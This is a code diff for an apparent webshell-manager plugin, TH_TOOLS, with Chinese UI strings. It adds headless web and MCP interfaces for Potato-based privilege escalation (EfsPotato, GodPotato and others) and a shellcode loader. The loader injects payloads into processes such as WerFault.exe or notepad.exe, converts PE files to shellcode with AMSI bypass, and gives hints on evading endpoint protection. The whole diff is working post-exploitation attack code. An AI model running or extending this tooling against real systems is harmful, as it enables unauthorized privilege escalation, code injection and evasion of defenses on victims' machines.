@@ -223,14 +223,30 @@ public abstract class TH_TOOLS implements Plugin {
             @McpParam(name = "command", required = true, desc = "要执行的命令 (建议 cmd /c 前缀, 如: cmd /c whoami)"),
             @McpParam(name = "plugin", defaultValue = "EfsPotato", desc = "提权插件: EfsPotato/BadPotato/GodPotato/SweetPotato/PrintNotifyPotato/McpManagementPotato/不使用插件(直接注入)。不同系统成功率不同, 建议多试几个") })
     public String mcpExec(Map<String, Object> args) {
+        return mcpExec(args, null);
+    }
+
+    /** Headless Web / MCP command elevation with optional progress callback and cancellation check. */
+    public String mcpExec(Map<String, Object> args, java.util.function.BiConsumer<Integer, String> progressSink) {
         String plugin = String.valueOf(args.getOrDefault("plugin", "EfsPotato"));
         String cmd = String.valueOf(args.get("command"));
         if (cmd == null || cmd.trim().isEmpty()) return "缺少参数: command";
         try {
+            if (Thread.currentThread().isInterrupted()) {
+                return "任务已取消";
+            }
             this.CurrentPlugin = plugin;
+            emitThProgress(progressSink, 20, "[*] 加载提权插件: " + plugin + "...");
             if (!this.loadPlugin(this.CurrentPlugin)) return "插件加载失败: " + plugin;
+            if (Thread.currentThread().isInterrupted()) {
+                return "任务已取消";
+            }
             this.Excute_cmd = cmd;
+            emitThProgress(progressSink, 60, "[*] 通过 " + plugin + " 执行命令...");
             byte[] result = this.ExeCuteCmd();
+            if (Thread.currentThread().isInterrupted()) {
+                return "任务已取消";
+            }
             String resultString = this.encoding.Decoding(result);
             if (this.isElevateSuccess(resultString)) {
                 this.markGlobalElevateEnabled();
@@ -239,6 +255,148 @@ public abstract class TH_TOOLS implements Plugin {
             return resultString;
         } catch (Exception e) {
             return "执行失败: " + (e.getMessage() != null ? e.getMessage() : e.toString());
+        }
+    }
+
+    protected static void emitThProgress(java.util.function.BiConsumer<Integer, String> progressSink, int pct, String text) {
+        if (progressSink != null) {
+            progressSink.accept(pct, text);
+        }
+    }
+
+    /** Headless Web API entry for TH_TOOLS Shellcode Loader (raw shellcode / PE / .NET exe). */
+    public String execHeadlessShellcode(String plugin, String executeFile, byte[] payloadBytes) throws Exception {
+        return execHeadlessShellcode(plugin, executeFile, payloadBytes, null);
+    }
+
+    /** Headless Web API entry for TH_TOOLS Shellcode Loader with progress streaming & cancellation checks. */
+    public String execHeadlessShellcode(String plugin, String executeFile, byte[] payloadBytes,
+                                        java.util.function.BiConsumer<Integer, String> progressSink) throws Exception {
+        return execShellcodeCore(plugin, executeFile, payloadBytes, progressSink);
+    }
+
+    /** Single shared execution path for both GUI custom-payload click and Web API headless shellcode loader. */
+    protected String execShellcodeCore(String plugin, String executeFile, byte[] payloadBytes,
+                                       java.util.function.BiConsumer<Integer, String> progressSink) throws Exception {
+        if (Thread.currentThread().isInterrupted()) {
+            throw new InterruptedException("任务已取消");
+        }
+        if (payloadBytes == null || payloadBytes.length == 0) {
+            throw new IllegalArgumentException("请提供 Shellcode Hex 或上传可执行/Shellcode 文件");
+        }
+        StringBuilder log = new StringBuilder();
+        String chosenPlugin = (plugin == null || plugin.trim().isEmpty()) ? PLUGIN_OPTION_NONE : plugin.trim();
+        this.CurrentPlugin = chosenPlugin;
+        String targetExe = (executeFile == null || executeFile.trim().isEmpty())
+                ? "C:\\Windows\\System32\\WerFault.exe" : executeFile.trim();
+        this.Excute_cmd = targetExe;
+        if (this.excuteFileComboBox != null) {
+            this.excuteFileComboBox.setSelectedItem(targetExe);
+        }
+        boolean usePlugin = !PLUGIN_OPTION_NONE.equals(chosenPlugin) && !"none".equalsIgnoreCase(chosenPlugin);
+        log.append(String.format("[INFO] Payload 大小: %d bytes\n", payloadBytes.length));
+        log.append(String.format("[INFO] 注入目标: %s\n", targetExe));
+        if (targetExe.toLowerCase(Locale.ENGLISH).contains("werfault.exe") && usePlugin) {
+            log.append("[WARN] 注意: WerFault.exe 可能在插件启动后很快退出，建议改为 notepad.exe 或 spoolsv.exe。\n");
+        }
+        emitThProgress(progressSink, 15, log.toString());
+        if (Thread.currentThread().isInterrupted()) {
+            throw new InterruptedException("任务已取消");
+        }
+
+        byte[] result;
+        java.io.ByteArrayOutputStream runBuf = new java.io.ByteArrayOutputStream();
+        java.io.PrintStream ps = new java.io.PrintStream(runBuf, true, "UTF-8");
+        if (usePlugin && this.loadPlugin(this.CurrentPlugin)) {
+            emitThProgress(progressSink, 35, log.toString() + "[INFO] 正在准备提权注入 Payload...\n");
+            if (Thread.currentThread().isInterrupted()) {
+                throw new InterruptedException("任务已取消");
+            }
+            result = invokeElevatedShellcodePlugin(chosenPlugin, targetExe, payloadBytes, ps, log, progressSink);
+        } else {
+            log.append(usePlugin ? "[WARN] 插件加载失败或无效，降级为直接注入模式...\n" : "[INFO] 直接注入模式（未使用提权插件）...\n");
+            emitThProgress(progressSink, 35, log.toString());
+            if (Thread.currentThread().isInterrupted()) {
+                throw new InterruptedException("任务已取消");
+            }
+            byte[] directShellcode = convertPayloadToShellcode(payloadBytes, "", true, ps);
+            if (Thread.currentThread().isInterrupted()) {
+                throw new InterruptedException("任务已取消");
+            }
+            emitThProgress(progressSink, 65, log.toString() + "[INFO] 正在直接注入目标进程...\n");
+            result = this.runShellcode(targetExe, directShellcode, 7000);
+        }
+
+        if (runBuf.size() > 0) {
+            log.append(runBuf.toString("UTF-8"));
+        }
+        String resultString = this.encoding.Decoding(result);
+        log.append("\n====== 执行结果 ======\n");
+        if (resultString != null && !resultString.isEmpty()) {
+            log.append(resultString);
+            if ("ok".equalsIgnoreCase(resultString.trim()) && usePlugin) {
+                log.append("\n[HINT] 提示: 仅返回 ok 时 Shellcode 可能未生效。\n");
+                log.append("1. 尝试其他提权插件 (如 BadPotato/SweetPotato)\n");
+                log.append("2. 或切换为「不使用插件 (直接注入)」直接注入排查\n");
+                log.append("3. 确认注入目标 (如 notepad.exe) 未被终端防护拦截");
+            }
+        } else {
+            log.append("(Shellcode 已提交，无文本输出)");
+        }
+        log.append("\n======================\n");
+        if (this.isElevateSuccess(resultString)) {
+            this.markGlobalElevateEnabled();
+        }
+        return log.toString();
+    }
+
+    /** Subclasses (C#) can override to call native Potato EvalFunc instead of runNetPe. */
+    protected byte[] invokeElevatedShellcodePlugin(String plugin, String targetExe, byte[] rawPayloadBytes,
+                                                   PrintStream ps, StringBuilder log,
+                                                   java.util.function.BiConsumer<Integer, String> progressSink) throws Exception {
+        try {
+            byte[] shellcode = convertPayloadToShellcode(rawPayloadBytes, "", false, ps);
+            String tempFilePath = String.format("C:\\Users\\Public\\%s.tmp", UUID.randomUUID().toString());
+            String shellcodeB64 = functions.base64EncodeToString(shellcode);
+            boolean uploadSuccess = false;
+            try {
+                log.append(String.format("[INFO] 正在上传 Shellcode 到临时文件: %s\n", tempFilePath));
+                emitThProgress(progressSink, 45, log.toString());
+                if (Thread.currentThread().isInterrupted()) {
+                    throw new InterruptedException("任务已取消");
+                }
+                uploadSuccess = this.payload.uploadFile(tempFilePath, shellcodeB64.getBytes("UTF-8"));
+            } catch (Exception e) {
+                if (e instanceof InterruptedException) throw e;
+                log.append("[ERROR] 上传失败: ").append(e.getMessage()).append('\n');
+            }
+            if (uploadSuccess) {
+                try {
+                    String args = functions.base64EncodeToString(targetExe.getBytes("UTF-8")) + " "
+                            + functions.base64EncodeToString(tempFilePath.getBytes("UTF-8"));
+                    log.append(String.format("[INFO] 正使用 %s 进行提权并注入自定义 Payload...\n", plugin));
+                    emitThProgress(progressSink, 65, log.toString());
+                    if (Thread.currentThread().isInterrupted()) {
+                        throw new InterruptedException("任务已取消");
+                    }
+                    return this.runNetPe(args, this.getPluginByte(), 7000, ps);
+                } finally {
+                    this.payload.deleteFile(tempFilePath);
+                    log.append("[INFO] 已删除临时文件。\n");
+                }
+            }
+            log.append("[WARN] 临时文件上传失败，改用内联 Shellcode（可能不稳定）...\n");
+            emitThProgress(progressSink, 65, log.toString());
+            if (Thread.currentThread().isInterrupted()) {
+                throw new InterruptedException("任务已取消");
+            }
+            String args = functions.base64EncodeToString(targetExe.getBytes("UTF-8")) + " " + shellcodeB64;
+            return this.runNetPe(args, this.getPluginByte(), 7000, ps);
+        } catch (UnsupportedOperationException e) {
+            if (e.getMessage() != null && e.getMessage().contains("\u975e .NET \u7a0b\u5e8f\u96c6")) {
+                throw new Exception("提权模式不支持原生 PE，请换用 Shellcode、.NET 程序集，或切换「不使用插件 (直接注入)」。");
+            }
+            throw e;
         }
     }
 
@@ -503,106 +661,34 @@ public abstract class TH_TOOLS implements Plugin {
         String input = this.customPayloadArea.getText();
         if (input == null || input.trim().isEmpty()) {
             GOptionPane.showMessageDialog(UiFunction.getParentFrame(this.corePanel), "\u8bf7\u586b\u5165 Payload(Hex)\u5185\u5bb9!");
-        } else {
-            String payloadHex = input.replaceAll("[^0-9a-fA-F]", "");
-            if ((payloadHex.length() & 1) == 1) {
-                GOptionPane.showMessageDialog(UiFunction.getParentFrame(this.corePanel), "Hex \u5b57\u7b26\u4e32\u957f\u5ea6\u5fc5\u987b\u4e3a\u5076\u6570!");
-            } else {
-                try {
-                    byte[] payloadBytes = functions.hexToByte(payloadHex);
-                    byte[] result;
-
-                    this.shellcodeHex = payloadHex;
-                    this.Excute_cmd = this.excuteFileComboBox.getSelectedItem().toString();
-
-                    boolean usePlugin = this.CurrentPlugin != null
-                                     && !this.CurrentPlugin.isEmpty()
-                                     && !PLUGIN_OPTION_NONE.equals(this.CurrentPlugin);
-
-                    this.TextArea_shellcodeResult.append(String.format("\n[INFO] Payload \u5927\u5c0f: %d bytes", payloadBytes.length));
-                    this.TextArea_shellcodeResult.append(String.format("\n[INFO] \u6ce8\u5165\u76ee\u6807: %s", this.Excute_cmd));
-
-                    if (this.Excute_cmd.toLowerCase().contains("werfault.exe") && usePlugin) {
-                        this.TextArea_shellcodeResult.append("\n[WARN] \u6ce8\u610f: WerFault.exe \u53ef\u80fd\u5728\u63d2\u4ef6\u542f\u52a8\u540e\u5f88\u5feb\u9000\u51fa\u3002");
-                        this.TextArea_shellcodeResult.append("\n[WARN] \u5efa\u8bae\u6539\u4e3a notepad.exe \u6216 spoolsv.exe \u4ee5\u786e\u4fdd Shellcode \u6709\u8db3\u591f\u8fd0\u884c\u65f6\u95f4\u3002");
-                    }
-
-                    if (usePlugin && this.loadPlugin(this.CurrentPlugin)) {
-                        try {
-                            byte[] shellcode = this.getPayloadAsShellcode(payloadBytes, "");
-
-                            String tempFilePath = String.format("C:\\Users\\Public\\%s.tmp", UUID.randomUUID().toString());
-                            String shellcodeB64 = functions.base64EncodeToString(shellcode);
-                            boolean uploadSuccess = false;
-
-                            try {
-                                this.TextArea_shellcodeResult.append(String.format("\n[INFO] \u6b63\u5728\u4e0a\u4f20 Shellcode \u5230\u4e34\u65f6\u6587\u4ef6: %s", tempFilePath));
-                                uploadSuccess = this.payload.uploadFile(tempFilePath, shellcodeB64.getBytes());
-                            } catch (Exception e) {
-                                this.TextArea_shellcodeResult.append("\n[ERROR] \u4e0a\u4f20\u5931\u8d25: " + e.getMessage());
-                            }
-
-                            if (uploadSuccess) {
-                                try {
-                                    String args = functions.base64EncodeToString(this.Excute_cmd.getBytes()) + " " + functions.base64EncodeToString(tempFilePath.getBytes());
-
-                                    this.TextArea_shellcodeResult.append(String.format("\n[INFO] \u6b63\u4f7f\u7528 %s \u8fdb\u884c\u63d0\u6743\u5e76\u6ce8\u5165\u81ea\u5b9a\u4e49 Payload...", this.CurrentPlugin));
-                                    result = this.runNetPe(args, this.getPluginByte(), 7000, this.TextArea_shellcodeResult.getPrintStream());
-                                } finally {
-                                    this.payload.deleteFile(tempFilePath);
-                                    this.TextArea_shellcodeResult.append("\n[INFO] \u5df2\u5220\u9664\u4e34\u65f6\u6587\u4ef6\u3002");
-                                }
-                            } else {
-                                this.TextArea_shellcodeResult.append("\n[WARN] \u4e34\u65f6\u6587\u4ef6\u4e0a\u4f20\u5931\u8d25\uff0c\u6539\u7528\u5185\u8054 Shellcode\uff08\u53ef\u80fd\u4e0d\u7a33\u5b9a\uff09...");
-                                String args = functions.base64EncodeToString(this.Excute_cmd.getBytes()) + " " + shellcodeB64;
-                                result = this.runNetPe(args, this.getPluginByte(), 7000, this.TextArea_shellcodeResult.getPrintStream());
-                            }
-                        } catch (UnsupportedOperationException e) {
-                             if (e.getMessage().contains("\u975e .NET \u7a0b\u5e8f\u96c6")) {
-                                 throw new Exception("\u63d0\u6743\u6a21\u5f0f\u4e0d\u652f\u6301\u539f\u751f PE\uff0c\u8bf7\u6362\u7528 Shellcode \u6216 .NET \u7a0b\u5e8f\u96c6\u3002");
-                             }
-                             throw e;
-                        }
-                    } else {
-                        if (usePlugin) {
-                             this.TextArea_shellcodeResult.append("\n[WARN] \u63d2\u4ef6\u52a0\u8f7d\u5931\u8d25\u6216\u65e0\u6548\uff0c\u964d\u7ea7\u4e3a\u76f4\u63a5\u6ce8\u5165\u6a21\u5f0f...");
-                        } else {
-                             this.TextArea_shellcodeResult.append("\n[INFO] \u76f4\u63a5\u6ce8\u5165\u6a21\u5f0f\uff08\u672a\u4f7f\u7528\u63d0\u6743\u63d2\u4ef6\uff09...");
-                        }
-                        result = this.runShellcode(this.Excute_cmd, payloadBytes, 7000);
-                    }
-
-                    String resultString = this.encoding.Decoding(result);
-                    this.TextArea_shellcodeResult.append("\n\n====== \u6267\u884c\u7ed3\u679c ======\n");
-                    if (resultString != null && !resultString.isEmpty()) {
-                        this.TextArea_shellcodeResult.append(resultString);
-                        if (resultString.trim().equalsIgnoreCase("ok") && usePlugin) {
-                            this.TextArea_shellcodeResult.append("\n\n[HINT] \u63d0\u793a: \u4ec5\u8fd4\u56de 'ok' \u65f6 Shellcode \u53ef\u80fd\u672a\u5e94\u7528\u3002");
-                            this.TextArea_shellcodeResult.append("\n1. \u5c1d\u8bd5\u5176\u4ed6\u63d0\u6743\u63d2\u4ef6 (\u5982 BadPotato/SweetPotato)");
-                            this.TextArea_shellcodeResult.append("\n2. \u6216\u4f7f\u7528\u300c\u4e0d\u4f7f\u7528\u63d2\u4ef6\u300d\u6a21\u5f0f\u76f4\u63a5\u8fd0\u884c\u5e76\u6392\u67e5");
-                            this.TextArea_shellcodeResult.append("\n3. \u786e\u8ba4\u6ce8\u5165\u76ee\u6807 (\u5982 notepad.exe) \u672a\u88ab\u6740\u8f6f\u62e6\u622a");
-                        }
-                    } else {
-                        this.TextArea_shellcodeResult.append("(Shellcode \u5df2\u63d0\u4ea4\uff0c\u65e0\u6587\u672c\u8f93\u51fa)");
-                    }
-                     this.TextArea_shellcodeResult.append("\n======================\n");
-
-                     if (this.isElevateSuccess(resultString)) {
-                         boolean alreadyEnabled = isGlobalElevateEnabled(this.shellEntity);
-                         this.markGlobalElevateEnabled();
-                         if (!alreadyEnabled) {
-                             showElevateSuccessDialog();
-                         }
-                    }
-                } catch (Exception var6) {
-                    GOptionPane.showMessageDialog(UiFunction.getParentFrame(this.corePanel), var6.getMessage());
-                }
+            return;
+        }
+        String payloadHex = input.replaceAll("[^0-9a-fA-F]", "");
+        if ((payloadHex.length() & 1) == 1) {
+            GOptionPane.showMessageDialog(UiFunction.getParentFrame(this.corePanel), "Hex \u5b57\u7b26\u4e32\u957f\u5ea6\u5fc5\u987b\u4e3a\u5076\u6570!");
+            return;
+        }
+        try {
+            byte[] payloadBytes = functions.hexToByte(payloadHex);
+            this.shellcodeHex = payloadHex;
+            String targetExe = this.excuteFileComboBox.getSelectedItem().toString();
+            boolean alreadyEnabled = isGlobalElevateEnabled(this.shellEntity);
+            String out = execShellcodeCore(this.CurrentPlugin, targetExe, payloadBytes, null);
+            this.TextArea_shellcodeResult.append("\n" + out);
+            if (!alreadyEnabled && isGlobalElevateEnabled(this.shellEntity)) {
+                showElevateSuccessDialog();
             }
+        } catch (Exception var6) {
+            GOptionPane.showMessageDialog(UiFunction.getParentFrame(this.corePanel), var6.getMessage());
         }
     }
 
     private byte[] getPayloadAsShellcode(byte[] payload, String args) throws Exception {
-        if (payload.length >= 2 && payload[0] == 77 && payload[1] == 90) { // MZ Header
+        return convertPayloadToShellcode(payload, args, false, this.textArea_CmdResult.getPrintStream());
+    }
+
+    protected byte[] convertPayloadToShellcode(byte[] payload, String args, boolean allowNativePe, PrintStream printWriter) throws Exception {
+        if (payload != null && payload.length >= 2 && payload[0] == 77 && payload[1] == 90) { // MZ Header
             PE peContext = PEParser.parse(new ByteArrayInputStream(payload));
             if (peContext.getOptionalHeader().getDataDirectory(14).getVirtualAddress() != 0) { // .NET Check
                 DotNetGenerateInfo dotNetGenerateInfo = new DotNetGenerateInfo();
@@ -610,10 +696,16 @@ public abstract class TH_TOOLS implements Plugin {
                 dotNetGenerateInfo.bypassAmsi = true;
                 dotNetGenerateInfo.isX64 = this.payload.isX64();
                 dotNetGenerateInfo.commandLine = args;
-                return PeLoader.dotnetPeToShellcode(payload, dotNetGenerateInfo, this.textArea_CmdResult.getPrintStream());
-            } else {
-                throw new UnsupportedOperationException("\u975e .NET \u7a0b\u5e8f\u96c6");
+                return PeLoader.dotnetPeToShellcode(payload, dotNetGenerateInfo, printWriter);
             }
+            if (allowNativePe) {
+                byte[] sc = PeLoader.peToShellcode(payload, printWriter);
+                if (sc == null || sc.length == 0) {
+                    throw new UnsupportedOperationException("PeToShellcode \u5931\u8d25");
+                }
+                return sc;
+            }
+            throw new UnsupportedOperationException("\u975e .NET \u7a0b\u5e8f\u96c6");
         }
         return payload; // Assume it's already shellcode
     }
